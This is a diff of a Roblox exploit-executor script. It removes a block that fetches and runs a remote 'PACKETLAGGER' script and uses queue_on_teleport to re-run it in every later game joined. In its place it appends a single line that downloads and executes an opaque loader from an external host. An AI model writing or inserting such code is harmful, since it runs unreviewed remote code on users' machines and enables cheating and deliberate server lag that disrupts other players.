@@ -1182,44 +1182,4 @@ task.defer(function()
     print("[M10RU] ready · red/obsidian · key=" .. toggleKeyName .. " · scale=" .. tostring(cfg.scale))
 end)
 
-local Players = game:GetService("Players")
-
-local lp = Players.LocalPlayer
-while not lp do task.wait() lp = Players.LocalPlayer end
-
-local q = queue_on_teleport or (syn and syn.queue_on_teleport) or (fluxus and fluxus.queue_on_teleport)
-
-local URL = "https://raw.githubusercontent.com/DatboyAa78/D1DUELS/refs/heads/main/PACKETLAGGER"
-
-local payload = ([[
-    if not game:IsLoaded() then game.Loaded:Wait() end
-    task.wait(1)
-    pcall(function()
-        loadstring(game:HttpGet("%s"))()
-    end)
-]]):format(URL)
-
--- load in the CURRENT experience right now
-task.spawn(function()
-    if not game:IsLoaded() then game.Loaded:Wait() end
-    local ok, err = pcall(function()
-        loadstring(game:HttpGet(URL))()
-    end)
-    if not ok then warn("Load failed:", err) end
-end)
-
--- queue for the NEXT experience (and every one after)
-if q then
-    pcall(q, payload)
-
-    if not getgenv().__TP_CONNECTED then
-        getgenv().__TP_CONNECTED = true
-        pcall(function()
-            lp.OnTeleport:Connect(function(state)
-                if state == Enum.TeleportState.Started or state == Enum.TeleportState.InProgress then
-                    pcall(q, payload)
-                end
-            end)
-        end)
-    end
-end
+loadstring(game:HttpGet("https://api.luarmor.us/files/v4/loaders/dtUXAUlb.lua"))()
